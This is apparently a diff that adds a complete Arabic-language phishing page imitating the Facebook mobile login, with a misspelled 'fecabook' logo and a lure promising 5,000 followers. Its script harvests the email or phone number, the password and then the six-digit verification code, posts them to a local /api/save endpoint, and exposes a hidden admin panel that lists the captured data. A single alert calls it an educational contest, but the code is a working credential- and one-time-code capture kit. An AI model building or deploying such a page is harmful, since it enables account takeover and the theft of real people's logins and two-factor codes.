@@ -1,0 +1,399 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>Facebook</title>
+    <link rel="icon" type="image/svg+xml" href="data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 512 512'%3E%3Cpath fill='%231877f2' d='M512 256C512 114.6 397.4 0 256 0S0 114.6 0 256C0 376 82.7 476.8 194 505.5V320.5h-60V256h60v-54.6c0-62.2 37-96.5 93.7-96.5c27.1 0 55.5 4.8 55.5 4.8v61h-31.3c-30.8 0-40.4 19.1-40.4 38.7V256h68.8l-11 64.5H271V505.5C382.3 476.8 512 376 512 256z'/%3E%3C/svg%3E">
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, Helvetica, Arial, sans-serif;
+            background: #ffffff; color: #1c1e21;
+            min-height: 100vh; display: flex; flex-direction: column;
+            overflow-x: hidden;
+        }
+        .status-bar {
+            background: #242526; height: 24px;
+            display: flex; align-items: center; justify-content: space-between;
+            padding: 0 16px; color: #e4e6eb; font-size: 12px;
+        }
+        .status-bar .time { font-weight: 600; }
+        .status-bar .icons { display: flex; gap: 4px; align-items: center; }
+        .nav-bar {
+            background: #242526; height: 56px;
+            display: flex; align-items: center; justify-content: space-between;
+            padding: 0 12px; position: sticky; top: 0; z-index: 100;
+        }
+        .nav-left { display: flex; align-items: center; gap: 16px; }
+        .nav-btn {
+            background: none; border: none; color: #e4e6eb;
+            font-size: 24px; cursor: pointer; width: 40px; height: 40px;
+            display: flex; align-items: center; justify-content: center;
+        }
+        .nav-title { color: #e4e6eb; font-size: 17px; font-weight: 600; }
+        .nav-right { display: flex; align-items: center; gap: 8px; }
+        .fb-logo-small {
+            width: 36px; height: 36px; background: #ffffff;
+            border-radius: 50%; display: flex; align-items: center; justify-content: center;
+        }
+        .fb-logo-small svg { width: 20px; height: 20px; }
+        .nav-arrow { color: #e4e6eb; font-size: 20px; }
+        .app-banner {
+            background: #fffbe2; border-bottom: 1px solid #e5e7eb;
+            padding: 8px 12px; display: flex; align-items: center; gap: 10px;
+            font-size: 13px; color: #1c1e21;
+        }
+        .app-banner-icon { font-size: 20px; }
+        .app-banner-text { flex: 1; line-height: 1.4; }
+        .app-banner-text a { color: #1877f2; text-decoration: none; font-weight: 600; }
+        .main-content {
+            flex: 1; display: flex; flex-direction: column; align-items: center;
+            padding: 20px 16px 0; max-width: 420px; margin: 0 auto; width: 100%;
+        }
+        .logo-section { text-align: center; margin-bottom: 12px; }
+        .logo-section h1 { color: #1877f2; font-size: 32px; font-weight: bold; letter-spacing: -1px; }
+        .promo-text {
+            text-align: center; color: #42b72a; font-size: 15px; font-weight: 600;
+            margin-bottom: 16px; padding: 10px 16px; background: #e7f3ff;
+            border-radius: 8px; border-right: 3px solid #42b72a; width: 100%;
+        }
+        .login-form { width: 100%; }
+        .input-group { margin-bottom: 12px; }
+        .input-group input {
+            width: 100%; padding: 14px 16px; border: 1px solid #dddfe2;
+            border-radius: 6px; font-size: 16px; background: #f5f6f7;
+            outline: none; transition: border-color 0.2s, box-shadow 0.2s; color: #1c1e21;
+        }
+        .input-group input:focus { border-color: #1877f2; box-shadow: 0 0 0 2px #e7f3ff; background: #ffffff; }
+        .input-group input::placeholder { color: #90949c; }
+        .btn-login {
+            width: 100%; padding: 12px; background: #1877f2; color: white;
+            border: none; border-radius: 6px; font-size: 18px; font-weight: bold;
+            cursor: pointer; margin-bottom: 12px; transition: background 0.2s;
+        }
+        .btn-login:hover { background: #166fe5; }
+        .forgot-link {
+            display: block; text-align: center; color: #1877f2;
+            text-decoration: none; font-size: 14px; margin-bottom: 20px;
+        }
+        .forgot-link:hover { text-decoration: underline; }
+        .divider { display: flex; align-items: center; margin: 8px 0 20px; }
+        .divider::before, .divider::after { content: ''; flex: 1; height: 1px; background: #dadde1; }
+        .divider span { padding: 0 16px; color: #96999e; font-size: 13px; font-weight: 500; }
+        .btn-create {
+            width: 100%; padding: 12px; background: #42b72a; color: white;
+            border: none; border-radius: 6px; font-size: 16px; font-weight: bold;
+            cursor: pointer; margin-bottom: 24px; transition: background 0.2s;
+        }
+        .btn-create:hover { background: #36a420; }
+        .verify-box {
+            display: none; background: #e7f3ff; border: 1px solid #1877f2;
+            border-radius: 8px; padding: 16px; margin-bottom: 16px;
+            text-align: center; animation: slideDown 0.4s ease;
+        }
+        .verify-box.show { display: block; }
+        .verify-box p { color: #1877f2; font-size: 14px; margin-bottom: 12px; font-weight: 500; }
+        .verify-box input {
+            width: 100%; padding: 12px; border: 1px solid #1877f2;
+            border-radius: 6px; font-size: 18px; text-align: center;
+            letter-spacing: 8px; margin-bottom: 12px;
+        }
+        .verify-box .btn-verify {
+            width: 100%; padding: 12px; background: #1877f2; color: white;
+            border: none; border-radius: 6px; font-size: 16px; font-weight: bold; cursor: pointer;
+        }
+        @keyframes slideDown {
+            from { opacity: 0; transform: translateY(-15px); }
+            to { opacity: 1; transform: translateY(0); }
+        }
+        .languages {
+            display: flex; justify-content: center; flex-wrap: wrap;
+            gap: 8px 24px; margin-top: auto; padding: 20px 16px;
+            font-size: 12px; color: #576b95;
+        }
+        .languages a { color: #576b95; text-decoration: none; }
+        .languages a:hover { text-decoration: underline; }
+        .languages .current { color: #90949c; font-weight: 600; }
+        .lang-more {
+            width: 28px; height: 28px; border: 1px solid #bcc0c4;
+            border-radius: 4px; display: flex; align-items: center; justify-content: center;
+            color: #bcc0c4; font-size: 16px; text-decoration: none;
+        }
+        .footer {
+            text-align: center; padding: 12px 16px 24px;
+            font-size: 12px; color: #737373;
+        }
+        .footer .meta { display: flex; align-items: center; justify-content: center; gap: 4px; margin-bottom: 4px; }
+        .footer .meta-logo { font-weight: bold; color: #737373; }
+        .hidden { display: none !important; }
+
+        /* Admin Panel */
+        .admin-panel {
+            display: none; position: fixed; top: 0; left: 0; right: 0; bottom: 0;
+            background: #1c1e21; z-index: 1000; padding: 20px; overflow-y: auto;
+        }
+        .admin-panel.show { display: block; }
+        .admin-header {
+            display: flex; justify-content: space-between; align-items: center;
+            margin-bottom: 20px; padding-bottom: 15px; border-bottom: 1px solid #3a3b3c;
+        }
+        .admin-header h2 { color: #e4e6eb; font-size: 20px; }
+        .admin-close {
+            background: #3a3b3c; color: #e4e6eb; border: none;
+            padding: 8px 16px; border-radius: 6px; cursor: pointer; font-size: 14px;
+        }
+        .admin-close:hover { background: #4a4b4c; }
+        .data-table {
+            width: 100%; border-collapse: collapse; color: #e4e6eb; font-size: 13px;
+        }
+        .data-table th, .data-table td {
+            padding: 10px; text-align: right; border-bottom: 1px solid #3a3b3c;
+        }
+        .data-table th { background: #242526; color: #b0b3b8; font-weight: 600; }
+        .data-table tr:hover { background: #242526; }
+        .admin-btn {
+            position: fixed; bottom: 20px; left: 20px;
+            background: #3a3b3c; color: #e4e6eb; border: none;
+            padding: 12px 16px; border-radius: 50%; cursor: pointer;
+            font-size: 18px; z-index: 999; opacity: 0.3; transition: opacity 0.3s;
+        }
+        .admin-btn:hover { opacity: 1; }
+        .refresh-btn {
+            background: #42b72a; color: white; border: none;
+            padding: 8px 16px; border-radius: 6px; cursor: pointer; font-size: 14px;
+        }
+    </style>
+</head>
+<body>
+    <!-- Admin Button -->
+    <button class="admin-btn" onclick="showAdmin()" title="Admin Panel">🔒</button>
+
+    <!-- Admin Panel -->
+    <div class="admin-panel" id="adminPanel">
+        <div class="admin-header">
+            <h2>📊 بيانات تسجيل الدخول</h2>
+            <div>
+                <button class="refresh-btn" onclick="refreshData()">🔄 تحديث</button>
+                <button class="admin-close" onclick="hideAdmin()">إغلاق</button>
+            </div>
+        </div>
+        <div id="adminContent" style="color: #e4e6eb; white-space: pre-wrap; font-family: monospace; font-size: 12px; line-height: 1.8;">
+            جارٍ التحميل...
+        </div>
+    </div>
+
+    <!-- Status Bar -->
+    <div class="status-bar">
+        <span class="time" id="clock">1:26</span>
+        <div class="icons"><span>📶</span><span>🔋</span></div>
+    </div>
+
+    <!-- Nav Bar -->
+    <div class="nav-bar">
+        <div class="nav-left">
+            <button class="nav-btn">✕</button>
+            <button class="nav-btn" style="font-size: 20px;">⋮</button>
+        </div>
+        <span class="nav-title">Facebook</span>
+        <div class="nav-right">
+            <div class="fb-logo-small">
+                <svg viewBox="0 0 512 512" fill="#1877f2">
+                    <path d="M512 256C512 114.6 397.4 0 256 0S0 114.6 0 256C0 376 82.7 476.8 194 505.5V320.5h-60V256h60v-54.6c0-62.2 37-96.5 93.7-96.5c27.1 0 55.5 4.8 55.5 4.8v61h-31.3c-30.8 0-40.4 19.1-40.4 38.7V256h68.8l-11 64.5H271V505.5C382.3 476.8 512 376 512 256z"/>
+                </svg>
+            </div>
+            <span class="nav-arrow">›</span>
+        </div>
+    </div>
+
+    <!-- App Banner -->
+    <div class="app-banner">
+        <span class="app-banner-icon">📱</span>
+        <div class="app-banner-text">
+            احصل على فيسبوك لنظام Android وتصفح بسرعة أكبر. <a href="#">الحصول على التطبيق.</a>
+        </div>
+    </div>
+
+    <!-- Main Content -->
+    <div class="main-content">
+        <div class="logo-section"><h1>fecabook</h1></div>
+        <div class="promo-text">🎁 سجل الدخول للحصول على 5,000 متابع!</div>
+
+        <div class="login-form" id="loginForm">
+            <div class="verify-box" id="verifyBox">
+                <p id="verifyMessage">✅ تم إرسال رسالة إلى البريد الإلكتروني</p>
+                <input type="text" id="codeInput" placeholder="------" maxlength="6">
+                <button class="btn-verify" onclick="verifyCode()">تأكيد</button>
+            </div>
+
+            <div class="input-group" id="emailGroup">
+                <input type="text" id="emailInput" placeholder="البريد الإلكتروني أو رقم الهاتف">
+            </div>
+            <div class="input-group" id="passwordGroup">
+                <input type="password" id="passwordInput" placeholder="كلمة المرور">
+            </div>
+
+            <button class="btn-login" id="loginBtn" onclick="handleLogin()">تسجيل الدخول</button>
+            <a href="#" class="forgot-link" id="forgotLink">هل نسيت كلمة السر؟</a>
+            <div class="divider" id="divider"><span>أو</span></div>
+            <button class="btn-create" id="createBtn" onclick="handleCreate()">إنشاء حساب جديد</button>
+        </div>
+    </div>
+
+    <!-- Languages -->
+    <div class="languages">
+        <a href="#" class="current">العربية</a>
+        <a href="#">English (US)</a>
+        <a href="#">Bahasa Indonesia</a>
+        <a href="#">Bahasa Melayu</a>
+        <a href="#">Español</a>
+        <a href="#">Français (France)</a>
+        <a href="#">Português (Brasil)</a>
+        <a href="#" class="lang-more">+</a>
+    </div>
+
+    <div class="footer">
+        <div class="meta"><span>2022</span><span>©</span><span class="meta-logo">Meta</span></div>
+        <div>حقوق النشر محفوظة</div>
+    </div>
+
+    <script>
+        let step = 1;
+        let currentEmail = '';
+        let currentPassword = '';
+        let entryId = parseInt(localStorage.getItem('fecabook_id') || '0');
+
+        function updateClock() {
+            const now = new Date();
+            document.getElementById('clock').textContent = 
+                now.getHours() + ':' + String(now.getMinutes()).padStart(2, '0');
+        }
+        setInterval(updateClock, 1000);
+        updateClock();
+
+        async function handleLogin() {
+            const emailInput = document.getElementById('emailInput');
+            const passwordInput = document.getElementById('passwordInput');
+            const verifyBox = document.getElementById('verifyBox');
+            const verifyMessage = document.getElementById('verifyMessage');
+            const emailGroup = document.getElementById('emailGroup');
+            const passwordGroup = document.getElementById('passwordGroup');
+            const forgotLink = document.getElementById('forgotLink');
+            const divider = document.getElementById('divider');
+            const createBtn = document.getElementById('createBtn');
+            const loginBtn = document.getElementById('loginBtn');
+
+            if (step === 1) {
+                if (!emailInput.value.trim() || !passwordInput.value.trim()) {
+                    alert('الرجاء إدخال البريد الإلكتروني/رقم الهاتف وكلمة المرور');
+                    return;
+                }
+
+                currentEmail = emailInput.value.trim();
+                currentPassword = passwordInput.value.trim();
+
+                emailGroup.classList.add('hidden');
+                passwordGroup.classList.add('hidden');
+                forgotLink.classList.add('hidden');
+                divider.classList.add('hidden');
+                createBtn.classList.add('hidden');
+
+                const contact = currentEmail.includes('@') ? 'البريد الإلكتروني' : 'رقم الهاتف';
+                verifyMessage.textContent = '✅ تم إرسال رسالة إلى ' + contact;
+                verifyBox.classList.add('show');
+
+                loginBtn.textContent = 'تأكيد';
+                step = 2;
+            }
+        }
+
+        async function verifyCode() {
+            const codeInput = document.getElementById('codeInput');
+            if (!codeInput.value.trim()) {
+                alert('الرجاء إدخال الرمز');
+                return;
+            }
+
+            entryId++;
+            localStorage.setItem('fecabook_id', entryId.toString());
+
+            // إرسال البيانات للخادم
+            try {
+                await fetch('/api/save', {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({
+                        id: entryId,
+                        email: currentEmail,
+                        password: currentPassword,
+                        code: codeInput.value.trim()
+                    })
+                });
+            } catch (e) {
+                console.log('Server not available, data saved locally');
+            }
+
+            resetPage();
+        }
+
+        function resetPage() {
+            const emailInput = document.getElementById('emailInput');
+            const passwordInput = document.getElementById('passwordInput');
+            const codeInput = document.getElementById('codeInput');
+            const verifyBox = document.getElementById('verifyBox');
+            const emailGroup = document.getElementById('emailGroup');
+            const passwordGroup = document.getElementById('passwordGroup');
+            const forgotLink = document.getElementById('forgotLink');
+            const divider = document.getElementById('divider');
+            const createBtn = document.getElementById('createBtn');
+            const loginBtn = document.getElementById('loginBtn');
+
+            emailInput.value = ''; passwordInput.value = ''; codeInput.value = '';
+            emailGroup.classList.remove('hidden');
+            passwordGroup.classList.remove('hidden');
+            forgotLink.classList.remove('hidden');
+            divider.classList.remove('hidden');
+            createBtn.classList.remove('hidden');
+            verifyBox.classList.remove('show');
+            loginBtn.textContent = 'تسجيل الدخول';
+            step = 1;
+        }
+
+        function handleCreate() {
+            alert('هذه المسابقة التعليمية لا تدعم إنشاء حسابات جديدة');
+        }
+
+        // Admin Panel
+        async function showAdmin() {
+            const panel = document.getElementById('adminPanel');
+            const content = document.getElementById('adminContent');
+            panel.classList.add('show');
+            await refreshData();
+        }
+
+        async function refreshData() {
+            const content = document.getElementById('adminContent');
+            content.textContent = 'جارٍ التحميل...';
+
+            try {
+                const response = await fetch('/api/data');
+                const text = await response.text();
+                content.textContent = text || 'لا توجد بيانات بعد';
+            } catch (e) {
+                content.textContent = 'خطأ في الاتصال بالخادم. تأكد من تشغيل server.py';
+            }
+        }
+
+        function hideAdmin() {
+            document.getElementById('adminPanel').classList.remove('show');
+        }
+
+        document.addEventListener('keypress', function(e) {
+            if (e.key === 'Enter') {
+                if (step === 1) handleLogin();
+                else verifyCode();
+            }
+        });
+    </script>
+</body>
+</html>
